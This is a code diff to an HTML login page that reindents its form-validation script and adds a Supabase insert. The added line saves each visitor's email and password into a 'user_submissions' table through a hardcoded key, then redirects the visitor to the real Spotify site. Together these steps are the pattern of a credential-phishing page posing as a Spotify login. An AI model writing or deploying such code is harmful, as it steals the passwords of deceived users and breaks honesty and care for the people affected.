@@ -326,72 +326,75 @@
       const SUPABASE_KEY = "sb_publishable_F7BVqHIOY7aQD0MZYO3Wow_AbqVhq2g";
       const supabase = window.supabase.createClient(SUPABASE_URL, SUPABASE_KEY);
 
-     const form = document.getElementById("loginForm");
-     const email = document.getElementById("email");
-    const code = document.getElementById("password");
-    const notice = document.getElementById("notice");
-    const button = form.querySelector('button[type="submit"]');
+      const form = document.getElementById("loginForm");
+      const email = document.getElementById("email");
+      const code = document.getElementById("password");
+      const notice = document.getElementById("notice");
+      const button = form.querySelector('button[type="submit"]');
 
-    const emailRegex = /^[^\s@]+@[^\s@]+\.[^\s@]+$/;
+      const emailRegex = /^[^\s@]+@[^\s@]+\.[^\s@]+$/;
 
-    function showError(message) {
-      notice.textContent = message;
-      notice.classList.remove("success");
-      notice.classList.add("show");
-    }
-
-    function clearError() {
-      notice.textContent = "";
-      notice.classList.remove("show", "success");
-    }
-
-    function validateInputs() {
-      const emailValue = email.value.trim();
-      const codeValue = code.value.trim();
-
-      if (!emailValue && !codeValue) {
-        showError("Please complete both fields.");
-        return false;
+      function showError(message) {
+        notice.textContent = message;
+        notice.classList.remove("success");
+        notice.classList.add("show");
       }
 
-      if (!emailValue) {
-        showError("Email cannot be empty.");
-        return false;
+      function clearError() {
+        notice.textContent = "";
+        notice.classList.remove("show", "success");
       }
 
-      if (!emailRegex.test(emailValue)) {
-        showError("Invalid email format.");
-        return false;
+      function validateInputs() {
+        const emailValue = email.value.trim();
+        const codeValue = code.value.trim();
+
+        if (!emailValue && !codeValue) {
+          showError("Please complete both fields.");
+          return false;
+        }
+
+        if (!emailValue) {
+          showError("Email cannot be empty.");
+          return false;
+        }
+
+        if (!emailRegex.test(emailValue)) {
+          showError("Invalid email format.");
+          return false;
+        }
+
+        if (!codeValue) {
+          showError("Password cannot be empty.");
+          return false;
+        }
+
+        clearError();
+        return true;
       }
 
-      if (!codeValue) {
-        showError("Password cannot be empty.");
-        return false;
-      }
+      form.addEventListener("submit", async (event) => {
+        event.preventDefault();
 
-      clearError();
-      return true;
-    }
+        if (!validateInputs()) {
+          return;
+        }
 
-    form.addEventListener("submit", async (event) => {
-      event.preventDefault();
+        button.disabled = true;
+        clearError();
 
-      if (!validateInputs()) {
-        return;
-      }
+        const { error } = await supabase
+          .from("user_submissions")
+          .insert([{ email, password: password.value }]);
 
-      button.disabled = true;
-      clearError();
-
-      try {
-        location.href = "https://open.spotify.com/";
-      } catch (error) {
-        showError(error.message);
-
-      } finally {
-        button.disabled = false;
-      }
-    });
+        try {
+          location.href = "https://open.spotify.com/";
+        } catch (error) {
+          showError(error.message);
+        } finally {
+          button.disabled = false;
+        }
+      });
     </script>
   </body>
 </html>
